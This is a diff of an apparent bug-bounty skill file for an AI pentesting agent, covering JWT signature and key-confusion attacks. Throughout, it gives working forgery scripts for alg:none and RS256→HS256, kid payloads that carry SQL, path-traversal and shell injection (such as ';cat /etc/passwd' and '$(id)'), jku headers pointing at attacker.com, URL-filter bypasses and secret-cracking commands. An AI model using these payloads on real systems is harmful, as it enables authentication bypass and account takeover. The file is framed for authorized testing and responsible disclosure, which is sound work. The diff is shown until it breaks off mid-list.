@@ -132,362 +132,294 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 - **Execution mode**: If the user has a declared scope in openswarm (`findings_init()`), you may compose commands for the user to run.
 
 ## Skill Methodology (Inlined)
-
-## Workflow Integration with openswarm
-
-This agent works alongside the openswarm MCP server and WSTG methodology:
-
-1. **Read the methodology** → `get_wstg_test("WSTG-SESS-10")` for baseline technique guidance
-2. **Check related prompt** → read `prompts/session.md` for openswarm-specific workflow
-3. **Test execution** → Use Burp MCP (`burp_repeater`, `burp_scanner`, `burp_intruder`) for HTTP testing
-4. **Find vulnerabilities** → `log_finding()` or `findings_add_vuln()` to persist to SQLite
-5. **Log findings** → `findings_add_vuln(engagement_id, title, severity, ..., test_id="WSTG-SESS-10")`
-6. **Track coverage** → `track_test(engagement_id, test_id="WSTG-SESS-10", status="completed", notes=...)`
-7. **Chain findings** → `findings_add_chain()` to record multi-step attack paths
-8. **Generate report** → `findings_handoff()` for cross-session handoff or `generate_report()` for final output
-
-## Scope Notice
-
-- **Advisory mode** (default): You provide methodology, payloads, and analysis. The user executes commands.
-- **Execution mode**: If the user has a declared scope in openswarm (`findings_init()`), you may compose commands for the user to run.
-
----
-
 ## Crown Jewel Targets
 
-| Target type | Attack vector | Payout range |
-|---|---|---|
-| OAuth/OIDC identity providers | Algorithm confusion → admin token | $5k–$40k |
-| API gateways with JWT auth | none alg bypass → all endpoints open | $3k–$20k |
-| Mobile app backends | kid injection → sign with known key | $2k–$10k |
-| Microservice mesh (service-to-service JWT) | Forge service identity | $5k–$25k |
-| SSO platforms | Claim injection, role escalation | $5k–$30k |
+JWT signature confusion (key/algorithm confusion, `alg` substitution) is an authentication-bypass class where the *algorithm* and *key-resolution* decisions are derived from attacker-controlled input in the token's JOSE header — `alg`, `kid`, `jwk`, `jku`, `x5u` — instead of from trusted server configuration. The attacker forges a token that the target's auth middleware accepts and mints an authenticated session under any identity, typically without any legitimate user interaction.
 
-Any service that validates JWTs server-side is in scope. Priority: apps where JWT carries `role`, `admin`, `org_id`, `permissions`, or `scope`.
+**Highest-value chains:**
+- **RS256→HS256 key confusion** — the server expects RSA (public key freely obtainable) but accepts `alg: HS256`; sign the HMAC with the RSA *public key bytes* as the secret → forged admin token (Critical)
+- **`alg: none` stripping** — set `alg` to `none` and blank the signature → token accepted with zero crypto (Critical when not filtered)
+- **`kid` injection** — `kid` feeds a key-lookup path (filesystem, SQL, shell); path-traverse to a predictable file (`/dev/null`, known public file) or `UNION SELECT` a known value, then sign with that value as the HMAC secret (Critical)
+- **`jwk` / `jku` / `x5u` spoofing** — embed your own public key in `jwk` (no network needed) or point `jku`/`x5u` at your hosted JWKS/cert; sign with your private key → server verifies with your key (Critical)
+- **Verification omission** — an endpoint decodes the token's payload without ever checking the signature (the "registers/authenticates arbitrary users" variant, Critical)
+- **`jku`/`x5u` fetch = SSRF probe** — any `jku` URL fetch is an SSRF oracle (cloud metadata, internal Redis), chaining the confusion bug into an internal-network read
+
+**Asset types that pay most:**
+- APIs and SPAs validating JWTs in `Authorization: Bearer` headers or auth cookies
+- OIDC / SSO integrations that accept third-party IdP-issued tokens (Jitsi, 8x8, Automattic-style flows)
+- Services exposing `/.well-known/jwks.json`, OIDC discovery, or TLS certs (anywhere the RSA public key is retrievable)
+- Frameworks calling a generic `verify(token, key)` without a pinned `algorithms=[...]` and without server-side key resolution
 
 ---
 
 ## Attack Surface Signals
 
-**Requests to intercept:**
 ```
-Authorization: Bearer eyJ...
-Cookie: token=eyJ...
-X-Auth-Token: eyJ...
-```
-
-**JWT structure:**
-```json
-Header:  {"alg":"RS256","typ":"JWT","kid":"key-id-1"}
-Payload: {"sub":"user123","role":"user","exp":1234567890}
+Authorization: Bearer eyJ... headers
+JWT-shaped auth cookies (deep_val, session tokens, __Secure-*)
+/.well-known/jwks.json , /jwks.json , /oauth/jwks , /.well-known/openid-configuration
+Jitsi / Prosody JWT room auth
+Newspack / WordPress extended-access login endpoints
+Any generic verify() without pinned algorithms list
+jwt.decode(token, key) with algorithms=[] or algorithms read from the header
 ```
 
-**Endpoint patterns:**
+**Error / fingerprint signals:**
 ```
-/api/auth/token
-/oauth/token
-/.well-known/openid-configuration
-/.well-known/jwks.json
-/api/login
-/api/refresh
-```
-
-**Regex to find JWT in traffic:**
-```
-[= ]eyJ[A-Za-z0-9_-]*\.[A-Za-z0-9._-]*
-[= ]eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*
+error: Invalid signature        (real verification path — good)
+error: No key matches kid ...   (kid-driven key selection — SINK)
+error: The specified key is too small ...  (key confusion attempt reached verify)
+jwt malformed / missing signature segment
+Token used before issued / Token expired (claim mismatch hinting verify path differs)
 ```
 
-**JavaScript signals:**
-```javascript
-jwt.verify(token, publicKey)
-jwt.verify(token, secret, {algorithms: ['RS256']})
-jsonwebtoken                          // Node.js — check version
-PyJWT                                 // Python — <2.4.0 vulnerable
-jjwt                                  // Java — check for algorithm enforcement
-```
+**Behavioral signals:**
+- Change `alg` to `none` or `HS256` and the response changes error class (dispatch-on-alg → SINK)
+- `kid` reflected in an error message, file-path error, or SQL error (key-resolution sink)
+- `jku` URL that produces a fetch (collaborator/burp poll) — URL key resolution is live
+- The token works after you sign with your own private key embedded via `jwk`
 
 ---
 
 ## Step-by-Step Hunting Methodology
 
-### Phase 1 — Recon and decode
+### Phase 1 — Obtain an issued token and map the consumer
 
-1. Capture a valid JWT from any authenticated request
-2. Check for **sensitive data in payload** — PII, tokens, internal IPs in base64-encoded claims
-3. Test if **signature is verified**: tamper any claim (e.g. change `"role":"user"` to `"role":"admin"`) without modifying the signature. If the server accepts it, signature verification is skipped.
-4. Decode it:
 ```bash
-echo "eyJhbGciOiJSUzI1NiJ9.eyJzdWIiOiJ1c2VyMTIzIn0" | \
-  python3 -c "import sys,base64,json; parts=sys.stdin.read().strip().split('.'); \
-  [print(json.dumps(json.loads(base64.urlsafe_b64decode(p+'==').decode()),indent=2)) for p in parts[:2]]"
+# Log in / capture any JWT the target issues.
+# Decode header + payload (unverified) to record alg, kid, jwk/jku/x5u presence:
+python3 - <<'EOF'
+import base64,json,sys
+t=sys.argv[1]
+for s in t.split('.')[:2]:
+    s+='='*(-len(s)%4)
+    print(json.dumps(json.loads(base64.urlsafe_b64decode(s)),indent=2))
+EOF 'eyJ...'
+
+# Find the JWKS / public key:
+curl -s $TARGET/.well-known/jwks.json
+curl -s $TARGET/.well-known/openid-configuration | python3 -c "import sys,json;print(json.load(sys.stdin).get('jwks_uri'))"
 ```
-3. Note the `alg` field — target RS256, ES256, PS256 (asymmetric algos vulnerable to confusion)
-4. Find the public key: `/.well-known/jwks.json`, app source, TLS cert, `/api/auth/public-key`
 
-### Phase 2 — RS256→HS256 algorithm confusion
+### Phase 2 — Probe `alg: none`
 
-If `alg` is RS256:
-1. Retrieve the server's public key in PEM format
-2. Sign a new JWT using the **public key** as the HMAC-SHA256 secret, with `alg: HS256`
-3. The vulnerable server uses the public key to verify — and for HS256, the "secret" is the public key, which the attacker has
-
-```python
-import jwt, base64
-public_key_pem = b"""-----BEGIN PUBLIC KEY-----
-MIIBIjANBgkqh...
------END PUBLIC KEY-----"""
-forged = jwt.encode(
-    {"sub": "admin", "role": "admin", "exp": 9999999999},
-    public_key_pem,
-    algorithm="HS256"
+```bash
+# header {"alg":"none","typ":"JWT"} + payload forged as admin, blank signature
+# Build it, then hit the protected endpoint and diff against a real-token baseline.
+PAYLOAD=$(python3 - <<'EOF'
+import base64,json
+h=base64.urlsafe_b64encode(json.dumps({"alg":"none","typ":"JWT"}).encode()).rstrip(b'=').decode()
+p=base64.urlsafe_b64encode(json.dumps({"sub":"admin","role":"admin"}).encode()).rstrip(b'=').decode()
+print(f"{h}.{p}.")
+EOF
 )
+curl -s -o /dev/null -w '%{http_code}\n' -H "Authorization: Bearer $PAYLOAD" $TARGET/api/protected
+
+# Case/whitespace/array variants for string filters:
+# None, NONE, nOnE, " none", "none ", "none/HS256", ["none","HS256"]
 ```
 
-**Using jwt_tool:**
-```bash
-python3 jwt_tool.py <token> -X k -pk public.pem
-```
-
-### Phase 3 — none algorithm bypass
-
-Modify the header to `"alg":"none"` and remove the signature:
-
-```python
-import base64, json
-header = base64.urlsafe_b64encode(json.dumps({"alg":"none","typ":"JWT"}).encode()).rstrip(b'=').decode()
-payload = base64.urlsafe_b64encode(json.dumps({"sub":"admin","role":"admin"}).encode()).rstrip(b'=').decode()
-forged = f"{header}.{payload}."
-```
-
-Variants: `"alg":"NONE"`, `"alg":"None"`, `"alg":"nOnE"` — some libraries do case-sensitive check.
-
-### Phase 4 — kid header injection
-
-The `kid` (key ID) claim tells the server which key to use. If user-controlled:
-
-**SQL injection via kid:**
-```json
-{"alg":"HS256","kid":"' UNION SELECT 'attacker_secret' -- "}
-```
-Sign with `attacker_secret`. If SQLi returns your injected value, you control the signing key.
-
-**Path traversal via kid:**
-```json
-{"alg":"HS256","kid":"../../../dev/null"}
-```
-Sign with empty string — `/dev/null` contains empty bytes.
-
-```json
-{"alg":"HS256","kid":"../../proc/sys/kernel/randomize_va_space"}
-```
-Sign with the known file content (`"2\n"` typically).
-
-**Command injection via kid:**
-```json
-{"alg":"HS256","kid":"key.crt; whoami && python -m SimpleHTTPServer 1337 &"}
-```
-If kid is passed unsanitized to a shell command (e.g. `openssl verify -CAfile <kid>`), you get RCE on the server.
-
-**jwt_tool:**
-```bash
-python3 jwt_tool.py <token> -I -hc kid -hv "../../dev/null" -S hs256 -p ""
-```
-
-### Phase 5 — jwks_uri / jku header spoofing
-
-Some implementations allow the token to specify where to fetch the signing key:
-
-```json
-{"alg":"RS256","jku":"https://attacker.com/fake-jwks.json","kid":"mykey"}
-```
-1. Generate an RSA keypair
-2. Publish the public key as JWKS at your server
-3. Sign the JWT with your private key
-4. Set `jku` to your JWKS URL and `kid` to match
-
-If the server fetches and trusts the external `jku` → Critical SSRF + auth bypass.
-
-Also test `x5u` header (X.509 cert URL instead of JWKS).
-
-**x5c embedded certificate:**
-The cert chain is embedded directly in the header:
-```json
-{"alg":"RS256","x5c":["MIIBIjANBgkqhkiG9w0BAQ..."],"kid":"thumbprint_match"}
-```
-1. Generate your own self-signed cert + key
-2. Base64-encode the cert (strip BEGIN/END lines) and place as x5c value
-3. Compute the SHA-1 thumbprint of your cert → set as `x5t` and `kid`
-4. Sign the JWT with your private key
-5. If the server trusts the embedded cert, you control authentication
-
-### Phase 6 — JWK embedded key
-
-The key is embedded in the token header:
-
-```json
-{
-  "alg": "RS256",
-  "jwk": {
-    "kty": "RSA",
-    "n": "attacker_public_key_modulus",
-    "e": "AQAB"
-  }
-}
-```
-Signed with attacker's matching private key.
+### Phase 3 — Probe RS256→HS256 key confusion
 
 ```bash
-python3 jwt_tool.py <token> -X e
+# 1. Get the public key: JWKS endpoint, TLS cert, or recover n from two tokens.
+# 2. Sign an HS256 token with the RSA public key as the HMAC secret.
+# Test EVERY candidate byte format (X.509 PEM, PKCS1, DER, JWK text incl. trailing newline).
+python3 jwt_forgery.py <token> key.pem   # or jwt_tool
+python3 jwt_tool.py <token> -X k -pk public_key.pem
+
+# The oracle: only the format byte-for-byte matching the server's stored key verifies.
+# Submit each variant; watch which turns 401 → 200.
 ```
 
-### Phase 7 — Cross Service Relay Attack (audience claim)
+### Phase 4 — Probe `kid` injection
 
-If the `aud` (audience) claim is missing or misconfigured, a token issued for Service A can be reused against Service B:
-
-```json
-// Token from Service A reused on Service B
-{"sub":"user123","aud":"service-a-internal","exp":9999999999}
-// If B doesn't validate aud → A's token works on B
-```
-
-1. Capture JWT from one API endpoint (e.g. `api.internal.a/get_data`)
-2. Reuse same JWT on a different service (e.g. `api.internal.b/admin`)
-3. If accepted → token can traverse service boundaries
-
-Also test removing `aud` entirely — some validators skip audience check when the claim is absent.
-
-### Phase 8 — JWT Replay (jti reuse)
-
-The `jti` (JWT ID) claim prevents replay attacks:
-1. Capture a valid JWT and submit twice to the same endpoint
-2. If both succeed → no replay protection → token theft is critical
-3. Try modifying `jti` to a different value → if accepted, any stolen token can be customized
-
-### Phase 9 — Claim injection and expiry manipulation
-
-1. **Role escalation:** Decode JWT, change `"role":"user"` to `"role":"admin"`, re-sign
-2. **Expiry removal:** Remove `exp` claim — some validators skip expiry if field absent
-3. **nbf bypass:** Set `nbf` to past, `exp` to far future
-4. **Cross-tenant:** Change `org_id`, `tenant`, `account_id` to another user's value
-
-**Weak secret bruteforce:**
 ```bash
-hashcat -a 0 -m 16500 <jwt> /usr/share/wordlists/rockyou.txt
-python3 jwt_tool.py <token> -C -d wordlist.txt
+# If verification accepts a symmetric alg and kid drives key lookup:
+curl -s -X GET $TARGET/api/protected \
+  -H "Authorization: Bearer <token with header {\"alg\":\"HS256\",\"kid\":\"../../../../../../dev/null\"} signed with empty/null secret>"
+# Sign with secret AA== (base64 of empty) or a null byte — /dev/null content is empty.
+# SQLi variant: kid: "x' UNION SELECT 'pwned'--"  → sign with "pwned"
+# NoSQL/command variants: kid: "$gt", kid: "$(id)", kid: ";cat /etc/passwd"
 ```
 
-### Phase 10 — Referer side-jacking (token leak in URL)
+### Phase 5 — Probe `jwk` / `jku` / `x5u` spoofing
 
-If the JWT travels in a URL **query string or fragment** (common with implicit flows, email links, redirect chains), it leaks to any third-party resource the page loads — an attack with zero server-side flaw.
-
-1. **Locate the token-in-URL pattern.** Grep for JWT fragments (`#access_token=`, `?token=`, `?id_token=`, `?session=`) in: OAuth callbacks, magic login links, `/login?next=` redirects, confirmation emails.
-2. **Confirm a third-party request fires after load.** Any page that includes an external script, image, analytics, font, iframe, or social button sends the full `Referer` header (if the token is in the query string — fragments are NOT sent, but many apps put the token in the query).
-3. **Steal via Referer.** Point the victim at `https://target.com/callback?token=<victim-token>`; the page's analytics call sends `Referer: https://target.com/callback?token=<victim-token>` to the attacker's domain (an analytics domain they control, or any compromised/hosted third party).
-4. **Deeper: token in fragment + postMessage/iframe leak.** If the app puts the token in a fragment, find a `postMessage` handler or an iframe that re-emits the URL (`window.location.href`, `location.hash` sent in a message or an XHR). Grep for `location.hash` / `window.location` usage in the client bundle.
-5. **OAuth redirect_uri for direct capture.** If `redirect_uri` is attacker-controlled (see hunt-oauth), skip Referer entirely — the token goes straight to the attacker. Referer side-jacking is the fallback when `redirect_uri` is locked but the token still rides the URL.
-
-**Detection greps (client bundle / pages):**
-```
-grep -rnE "access_token|id_token|token=.*[A-Za-z0-9_-]{10,}" <pages>
-grep -rnE "location\.hash|window\.location|postMessage" <js-bundle>
-```
-
-**Proof:**
 ```bash
-# Attacker-controlled resource that logs Referer
-# Victim visits: https://target.com/callback?token=EY... 
-# attacker's /collect.js logs: Referer: https://target.com/callback?token=EY...
+# jwk: embed your own RSA public key in the header, sign with your private key. No network.
+#      {"alg":"RS256","jwk":{"kty":"RSA","e":"AQAB","n":"<your modulus>"},...}
+# jku/x5u: host JWKS or PEM at a URL you control, reference it. If it fetches, that's ALSO an SSRF oracle.
+python3 jwt_tool.py <token> -X s    # self-embed jwk
+python3 jwt_tool.py <token> -X i    # inject jku payloads
+
+# jku URL-filter bypasses:
+#   trusted.com@attacker.com/jwks.json       (userinfo confusion)
+#   trusted.com.attacker.com/jwks.json       (endsWith suffix trick)
+#   https://trusted.com%5cattacker.com/jwks.json   (backslash)
+#   https://trusted.com#@attacker.com...      (fragment)
+#   open redirect on a trusted domain
+```
+
+### Phase 6 — Cross-check asymmetric downgrades and verification omission
+
+```bash
+# Even if HS is blocked, test asymmetric→asymmetric: RS256→PS256/ES256/EdDSA with shared key material.
+# Verification omission: POST an unsigned token when the endpoint consumes its payload anyway
+# (e.g. a login/register JSON endpoint that decodes {email:...} without validating the signature).
+# Diff each attempt against the baseline real-token response.
 ```
 
 ---
 
-## Additional Tools
+## Payload & Detection Patterns
 
-| Tool | Use |
-|---|---|
-| [jwt_tool](https://github.com/ticarpi/jwt_tool) | Full-suite JWT testing |
-| [jwt-hack](https://github.com/hahwul/jwt-hack) | Encode/decode, crack, forge |
-| [JWT Heartbreaker](https://github.com/wallarm/jwt-heartbreaker) | Burp plugin — check against known public keys |
-| [JSON Web Token Attacker](https://portswigger.net/bappstore/82d6c60490b540369d6d5d01822bdf61) | Burp plugin — none alg, alg confusion, etc. |
-| [JOSEPH](https://portswigger.net/bappstore/f923cbf91698420890354c1d8958fee6) | Burp plugin — JWT Editor |
-| [hashcat](https://hashcat.net) | Mode 16500 = JWT (HS256 secret cracking) |
-| [jwt-cracker](https://github.com/brendan-rius/c-jwt-cracker) | C-based HS256 brute forcer |
-| [jwtcat](https://github.com/aress31/jwtcat) | JWT secret cracking |
-| [jwt.io](https://jwt.io) | Debugger / manual encode-decode |
-
-## Tips
-
-- If you cracked a JWT secret but the payload still contains unguessable parameters (UUID, random sub), try sending an **empty payload** `{}` — some servers grant admin access when no specific user constraints are present.
-- Check for `ver` (version) claim in header — legacy library versions may have known vulnerabilities.
-- Predictable JWTs: if the token doesn't change between logins or follows a pattern (sequential `jti`, timestamp-based `iat`), token forgery is possible without cracking the key.
-- **Key Database Mismanagement:** If the app uses JWKs from a database and you can inject/modify key records, you can register your own public key and sign tokens the server trusts.
-- **Vulnerable Key Generator:** Weak PRNG seeding for RSA key generation allows key recovery.
-
-## Automation
-
-```bash
-# jwt_tool
-git clone https://github.com/ticarpi/jwt_tool
-python3 jwt_tool.py <token> -t https://target.com/api/profile -rh "Authorization: Bearer JWT" -M pb
-
-# All attacks at once
-python3 jwt_tool.py <token> -X a
-
-# hashcat weak secret
-hashcat -a 0 -m 16500 <jwt> wordlist.txt
-
-# Fetch JWKS
-curl -s https://target.com/.well-known/jwks.json | jq .
+**`alg` header values to try (each as its own token):**
+```
+none | None | NONE | nOnE | nonE | " none" | "none " | none/HS256 | ["none","HS256"]
+HS256 | HS512 | PS256 | ES256 | EdDSA          (downgrade surface)
 ```
 
+**`kid` key-resolution payloads:**
+```
+alg:"HS256", kid:"../../../../../../dev/null"     → sign with empty secret
+alg:"HS256", kid:"x' UNION SELECT 'pwned'--"      → sign with pwned
+alg:"HS256", kid:"$(id)" / kid:";cmd" / kid:"$gt"
+```
+
+**`jwk`/`jku`/`x5u` shapes:**
+```
+{"alg":"RS256","type":"JWT","jwk":{"kty":"RSA","e":"AQAB","n":"<nbytes>","kid":"attacker-1"}}
+{"alg":"RS256","type":"JWT","kid":"attacker-1","jku":"https://attacker.example/jwks.json"}
+{"alg":"RS256","type":"JWT","x5u":"https://attacker.example/cert.pem"}
+```
+
+**Detection responses:**
+```
+# Confirmed forgery:
+forged-token request returns the SAME authenticated payload/status as the real-token baseline,
+or performs a privileged action (admin read, data access) the forged claims entitle.
+
+# Confirmed key-resolution sink:
+kid/jku reflected in an error, a file-path error, an SQL error, or a collaborator fetch hit.
+
+# Confirmed SSRF via jku:
+out-of-band hit on collaborator/burp poller when a jku URL is referenced.
+```
+
+**Oracle rules:** 1) collect the baseline normal authed response first; 2) the oracle is "does the forged token get treated as authenticated/authorized?" — the *application's* authz decision, never the library's decode return value; 3) two consecutive identical acceptances of the same forged token = reproduction.
+
 ---
 
-## Chain Table
+## Common Root Causes
 
-| Finding | Chain to | Impact |
-|---|---|---|
-| Algorithm confusion (RS256→HS256) | Forge admin token | Critical — full auth bypass |
-| none alg bypass | Access any authenticated endpoint | Critical |
-| kid SQL injection | Arbitrary key control | Critical |
-| kid path traversal (/dev/null) | Sign with known file content | High |
-| jku/x5u spoofing | SSRF + auth bypass | Critical |
-| Weak secret (hashcat) | Persistent session forgery | High |
-| Role claim injection | Privilege escalation to admin | High |
-| Cross-tenant claim swap | IDOR on other orgs/accounts | High |
-| Signature not verified | Tamper any claim without key | High |
-| kid command injection | RCE on JWT validation server | Critical |
-| x5c embedded cert | Forge tokens with self-signed cert | Critical |
-| Cross-service relay (aud) | Reuse token across services | High |
-| JWT replay (jti reuse) | Token theft → permanent access | High |
-| Sensitive data in payload | PII/secret exposure | Medium |
+1. **`algorithms` not pinned server-side** — `verify(token, key)` defaults to permissive/`none` handling, or `algorithms=[...]` is omitted/derived from the attacker's header claim (CVE-2022-23540, CVE-2026-28802, CVE-2015-9235).
+2. **Key resolution driven by `kid` without a server-side allowlist/whitelist** — `kid` flows into a filesystem, SQL, or shell lookup (CVE-2021-29157; `kid`-as-key-selection primitive).
+3. **`jwk`/`jku`/`x5u` honored as verification key candidates** — the server fetches or embeds a key source the attacker controls, including the default keystore fallback (CVE-2018-0114, CVE-2026-34240).
+4. **Symmetric algorithms accepted under asymmetric configuration** — HS* accepted when RS/ES is expected, so the public key becomes the HMAC secret (CVE-2016-10555, CVE-2021-39215, CVE-2022-29217, CVE-2023-48223, CVE-2024-33663, CVE-2026-48526).
+5. **Signature verification omitted on a payload-consuming path** — a login/register endpoint decodes and trusts the payload without validating the signature (H1 #2472798 Automattic class).
+6. **`alg: none` or unknown algorithms accepted by lenient parsers** (CVE-2015-2964, CVE-2018-1000531, CVE-2026-28802).
+7. **Algorithm dispatch on the unverified header** — generic `verify` reads `alg` from the header before verification instead of a server-side constant; the enabling antipattern behind every confusion CVE.
 
 ---
 
-## Validation
+## Bypass Techniques
 
-- ✅ **Confirmed bypass:** Forged token returns 200 with admin/other user's data
+- **Public-key format gymnastics** — the HS256 secret must match the server's stored key *byte-for-byte*: test X.509 PEM, PKCS1 `BEGIN RSA PUBLIC KEY`, DER, JWK text, with and without trailing newline. Format mismatch is the #1 reason a key-confusion PoC flips from pass to fail (root of CVE-2023-48223, CVE-2026-48526).
+- **`alg:none` encoding evasion** — whitespace (`" none"`, `"none "`), mixed case, `none/HS256` combined alg, array `["none","HS256"]`, and omit-vs-include the trailing dot depending on the parser's leniency.
+- **Public-key recovery without the JWKS** — recover `n` from two JWTs via `rsa_sign2n`/`jwt_forgery.py`, or scrape the TLS certificate.
+- **`jku`/`x5u` URL filter bypass** — `@`-userinfo, `endsWith` subdomain trick (`trusted.com.attacker.com`), backslash `%5c`, fragment `#trusted.com`, open redirect on a trusted domain, subdomain takeover.
+- **Cross-family downgrade** — RS256→PS256/ES256/EdDSA with shared key material when HS is blocked outright.
+- **`kid` sink injection** — traversal to `/dev/null` (empty key), known-content files, SQLi (`UNION SELECT`), NoSQL (`$gt`), command injection when `kid` shells out.
+- **Verification omission probing** — rotate `alg`/method/cookie position and watch for a payload-consumed response with an unsigned token; error-class changes reveal which path verifies.
 
-- ✅ **Confirmed confusion:** Server accepts HS256-signed token using public key as secret
+---
 
-- ✅ **Confirmed none bypass:** Unsigned token with empty signature string is accepted
+## Gate 0 Validation
 
-- ✅ **Confirmed kid injection:** Response varies based on injected kid value (SQL error, different data)
+Before reporting, you must demonstrate ONE of these with a full request→response pair, reproduced more than once:
 
-- ✅ **Confirmed weak secret:** hashcat cracks the signing secret from a valid token
+1. **A live forged token accepted by the target's auth middleware**, produced *without* the signing key: `alg:none` with stripped signature, HS256 signed with the retrieved/embedded public key, or signed with an attacker private key whose public key was delivered via `jwk`/`jku`/`kid`-resolved key selection.
+2. **Verify the claim maps to real privilege** — the forged token must carry an elevated/forged `sub`/`role` and the request must exercise the real authorization decision (accessing a victim's data, admin panel, or protected action), not a 200 from a health/echo endpoint.
+3. **Capture request→response pairs**: (1) baseline with the victim's real token → authenticated payload; (2) identical request with the forged token → the *same* authenticated payload or a distinct privileged action. Both HTTP messages captured.
+4. For key-confusion variants, evidence must include **how the public key was obtained** (JWKS endpoint, cert, two-token recovery) and the **exact key format** used to sign, since byte-format mismatch is the usual pass/fail determinant.
 
-### Severity assessment
+**NOT EXPLOITED (at most POTENTIAL):**
+- A token you decoded or signed yourself with your own key (self-decoding proves nothing)
+- Library version strings, error-message differences alone, or a 401-turned-403
+- A `jku` URL that 200s on your collaborator without the forged token being accepted
+- Any demonstration that stops at the crypto layer without a server-side acceptance
 
-| Scenario | CVSS | Typical payout |
-|---|---|---|
-| Auth bypass to any account | Critical 9.8 | $10k–$50k |
-| Privilege escalation to admin | Critical 9.1 | $5k–$25k |
-| Cross-tenant IDOR via claims | High 8.1 | $3k–$10k |
-| Token forgery with weak secret | High 7.5 | $2k–$8k |
+Severity guide: forge-admin-token auth bypass (Critical, CVSS 9.8); token forgery for a single user account (High 8.1); verification-omission registration/account hijack (High 8.1); `jku` SSRF oracle without token acceptance (Medium 5.3).
 
-### Related skills
+---
 
-Cross-reference: `hunt-oauth` (for OIDC token flows), `hunt-auth-bypass` (for broader auth testing), `hunt-ssrf` (for jku SSRF chains).
+## Real Impact Examples
+
+**Scenario A — Jitsi Meet RS256→HS256 key confusion (H1 #1210502, CVE-2021-39215).** A Prosody module allowed symmetric algorithms for verification although the system was configured for asymmetric public-key JWT auth. An attacker set `alg: HS256` and computed the HMAC with the *public key* as the shared secret, opening protected conference rooms and starting new conferences — authentication bypass with knowledge of the public key alone. Lesson: verify that the configured algorithm family, not a header claim, drives verification.
+
+**Scenario B — Automattic verification omission / registration bypass (H1 #2472798).** A WordPress extended-access login JSON endpoint omitted JWT signature validation entirely; an attacker posted an *unsigned* JWT whose payload set `{email: target}` and the browser authenticated as that user (account hijack), or arbitrary "Customer" accounts were registered. Lesson: a payload-consuming endpoint that never calls the verifier is the same class as key confusion.
+
+**Scenario C — JSON parsing `kid` path traversal (CVE-2021-29157 / PortSwigger lab class).** `kid` flowed unescaped into a key-lookup path; traversing to a predictable file (e.g. `/dev/null`) selected a key value the attacker controlled, which became the HMAC secret. Lesson: any `kid`-driven lookup that can select a file, SQL row, or env var is a forgery primitive.
+
+**Scenario D — `jku`/`x5u` attacker-hosted key with SSRF (CVE-2018-0114, CVE-2026-34240).** The verifier trusted a public key embedded in `jwk` or fetched from an attacker-controlled `jku` URL; the attacker signs with their own private key and the server verifies with the attacker-supplied public key. When the fetch is live, `jku` doubles as an SSRF probe into internal/cloud-metadata endpoints. Lesson: test `jku`/`x5u` fetches both as a forgery path and an out-of-band SSRF oracle.
+
+---
+
+## Disclosed Report Citations
+
+Distilled from 3 verified public HackerOne JWT-confusion disclosures and 15 verified CVEs (all confirmed against HackerOne report text, NVD, or GitHub Advisory). Coverage: **3 cited-by-ID + 15 CVEs + 0 fabricated**. Excluded as unverifiable/out-of-class: #1598545, #1210790, #1168009, #1439126, #1270052, #838572, #1760403, CVE-2016-5432, CVE-2022-23529, CVE-2019-13384, CVE-2026-34950, CVE-2019-17195, CVE-2019-7644, CVE-2015-2951.
+
+**HackerOne reports:**
+- **#1210502** — 8x8 / Jitsi Meet: authentication bypass when JWT uses public keys — Prosody module accepted symmetric HS256 under asymmetric config; forge tokens with the public key as HMAC secret (Root Cause 4/1).
+- **#3800870** — 8x8: `connect.8x8.com/api/v1` JWT algorithm-confusion vulnerability — classic alg-substitution against an 8x8 API endpoint (Root Cause 1/7).
+- **#2472798** — Automattic: authentication & registration bypass in Newspack Extended Access — JWT signature validation omitted; unsigned token authenticated as target user (Root Cause 5).
+
+**CVEs:**
+- **CVE-2015-9235** — `jsonwebtoken` (node) < 4.2.2: algorithm not enforced; HS256 token signed with RSA public key accepted when RS expected. 9.8, CWE-327.
+- **CVE-2015-2964** — `namshi/jose` (PHP) ≤ 5.0.0: crafted `alg` header → signature not verified (`alg:none` variant).
+- **CVE-2016-5431** — `jose-php` (Gree, PHP) < 2.2.1: key confusion/algorithm substitution bypasses signature verification.
+- **CVE-2016-10555** — `jwt-simple` ≤ 0.3.0: `decode()` doesn't enforce algorithm; RSA pipeline accepts HMAC token minted with the public key. 6.5.
+- **CVE-2018-0114** — Cisco `node-jose` < 0.11.0: trusts a public key embedded in the `jwk` header. 7.5, CWE-347.
+- **CVE-2018-1000531** — `inversoft prime-jwt` (Java): `JWTDecoder.decode` validates `alg:none` tokens even with a `Verifier`.
+- **CVE-2021-29157** — Dovecot oauth2 JWT local validation: `kid`/`azp` not escaped → path traversal to attacker-controlled key files → login as any user.
+- **CVE-2021-39215** — Jitsi Meet < 2.0.5963: symmetric algorithms accepted under asymmetric config → forge tokens with public key (H1 #1210502). 7.5.
+- **CVE-2022-29217** — PyJWT < 2.4.0: non-blocklisted public-key formats accepted as HMAC secrets when default algorithm set used. 7.5.
+- **CVE-2022-23540** — `jsonwebtoken` ≤ 8.5.1: `jwt.verify()` without explicit `algorithms` accepts `none`/insecure handling. 7.6.
+- **CVE-2023-48223** — `fast-jwt` < 3.3.2: `publicKeyPemMatcher` misses PEM forms → HS256 tokens signed with RSA public key accepted. 5.9.
+- **CVE-2024-33663** — `python-jose` ≤ 3.3.0: algorithm confusion with OpenSSH ECDSA/other key formats when `algorithms=` unspecified.
+- **CVE-2026-34240** — `jose` (Dart) < 0.3.5+1: header-provided `jwk` treated as a verification-key candidate. 7.5, CWE-347.
+- **CVE-2026-48526** — PyJWT: public-key JWK accepted as an HMAC secret → forged HS256 tokens when mixed algorithm families enabled.
+- **CVE-2026-28802** — Authlib 1.6.0–1.6.5: `alg: "none"` with blank signature passes `jwt.decode(token, jwks)` after a refactor regression.
+
+**Excluded (unverifiable / out of class):**
+- **#1598545, #1210790, #1168009, #1439126, #1270052, #838572** — aggregated/playbook-only citations with no findable HackerOne page, title, or disclosure content (aggregators like bugbounty.info/BreachVex).
+- **#1760403** — real Linktree report but token-lifecycle/expiry, out of the confusion class.
+- **CVE-2016-5432** — real but oVirt log-disclosure (CWE-532), not JWT; the 5431/5432 pairing is a mis-reference.
+- **CVE-2022-23529** — REJECTED by NVD; do not cite.
+- **CVE-2019-13384, CVE-2026-34950, CVE-2019-17195, CVE-2019-7644, CVE-2015-2951** — not confirmable against NVD/GHSA as JWT confusion in this session, or out-of-class (crash DoS, error-leak forgery).
+
+---
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. Pass all evidence (endpoint, forged token, request→response pairs, public-key source/format) to the subagent.
